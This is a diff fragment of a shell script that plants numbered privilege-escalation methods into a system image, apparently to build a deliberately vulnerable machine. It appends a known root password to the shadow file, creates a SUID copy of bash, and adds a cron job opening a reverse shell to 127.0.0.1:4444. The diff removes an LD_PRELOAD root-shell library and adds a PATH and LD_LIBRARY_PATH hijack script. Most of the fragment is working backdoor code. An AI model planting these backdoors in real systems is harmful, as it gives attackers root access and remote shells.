@@ -864,19 +864,15 @@ echo "root:root123" >> edit/etc/shadow
 cp /bin/bash edit/usr/local/bin/rootbash 2>/dev/null || true
 chmod 4755 edit/usr/local/bin/rootbash 2>/dev/null || true
 
-# Method 16: LD_PRELOAD
-cat > edit/home/nexus/priv_esc.so << 'SO'
-#include <stdio.h>
-#include <stdlib.h>
-#include <unistd.h>
-
-void _init() {
-    setuid(0);
-    setgid(0);
-    system("/bin/bash");
-}
-SO
-gcc -shared -fPIC -nostartfiles -o edit/home/nexus/priv_esc.so edit/home/nexus/priv_esc.so 2>/dev/null || echo "[!] LD_PRELOAD compilation failed"
+# Method 16: Environment variable escalation
+cat > edit/home/nexus/env_escalate << 'ENVESCALATE'
+#!/bin/bash
+echo "Environment escalation attempt..."
+export PATH=/home/nexus:$PATH
+export LD_LIBRARY_PATH=/home/nexus:$LD_LIBRARY_PATH
+echo "PATH and LD_LIBRARY_PATH modified for escalation"
+ENVESCALATE
+chmod +x edit/home/nexus/env_escalate
 
 # Method 17: User cron
 echo "*/2 * * * * nexus /bin/bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'" > edit/etc/cron.d/user_cron
